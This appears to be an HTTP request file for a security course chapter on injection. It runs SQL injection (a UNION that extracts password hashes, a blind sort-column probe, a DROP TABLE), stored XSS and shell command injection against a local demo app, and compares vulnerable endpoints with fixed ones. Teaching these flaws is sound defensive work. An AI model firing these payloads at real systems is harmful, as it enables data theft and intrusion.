@@ -1,0 +1,55 @@
+### Chapter 6: Injection. Run with the VS Code REST Client, Rider or Visual Studio.
+@host = http://localhost:5075
+
+### 1. Normal search
+GET {{host}}/vulnerable/ch06/products/search?q=mug
+
+### 2. SQL injection: UNION the users table into the product list
+GET {{host}}/vulnerable/ch06/products/search?q=%27%20UNION%20SELECT%20Id%2C%20UserName%20%7C%7C%20%27%3A%27%20%7C%7C%20PasswordHash%2C%200%20FROM%20Users%20--
+
+### 3. Blind injection through the sort column: is the first letter of admin's role 'A'?
+GET {{host}}/vulnerable/ch06/products/search?sort=CASE%20WHEN%20substr((SELECT%20Role%20FROM%20Users%20WHERE%20UserName%3D%27admin%27)%2C1%2C1)%3D%27A%27%20THEN%20Price%20ELSE%20-Price%20END
+
+### 4. Fixed: the same payloads are text, or rejected
+GET {{host}}/api/products/search?q=%27%20UNION%20SELECT%20Id%2C%20UserName%20%7C%7C%20%27%3A%27%20%7C%7C%20PasswordHash%2C%200%20FROM%20Users%20--
+
+###
+GET {{host}}/api/products/search?sort=Price%3BDROP%20TABLE%20Users
+
+### 5. Log in as alice and post a review with a script in it
+# @name login
+POST {{host}}/auth/token
+Content-Type: application/json
+
+{ "userName": "alice", "password": "alice-password" }
+
+###
+@token = {{login.response.body.access_token}}
+
+###
+POST {{host}}/api/products/2/reviews
+Authorization: Bearer {{token}}
+Content-Type: application/json
+
+{ "text": "<script>alert(document.domain)</script>" }
+
+### 6. Open both pages in a browser: the vulnerable one runs the script, the fixed one shows it as text
+GET {{host}}/vulnerable/ch06/products/2/reviews/page
+
+###
+GET {{host}}/api/products/2/reviews/page
+
+### 7. Command injection in the admin export (log in as admin first)
+# @name adminLogin
+POST {{host}}/auth/token
+Content-Type: application/json
+
+{ "userName": "admin", "password": "admin-password" }
+
+###
+POST {{host}}/vulnerable/ch06/admin/exports?name=x%27%20%3B%20id%20%3E%20%2Ftmp%2Fpwned%20%3B%20echo%20%27
+Authorization: Bearer {{adminLogin.response.body.access_token}}
+
+### Fixed: 400
+POST {{host}}/api/admin/exports?name=x%27%20%3B%20id%20%3E%20%2Ftmp%2Fpwned%20%3B%20echo%20%27
+Authorization: Bearer {{adminLogin.response.body.access_token}}
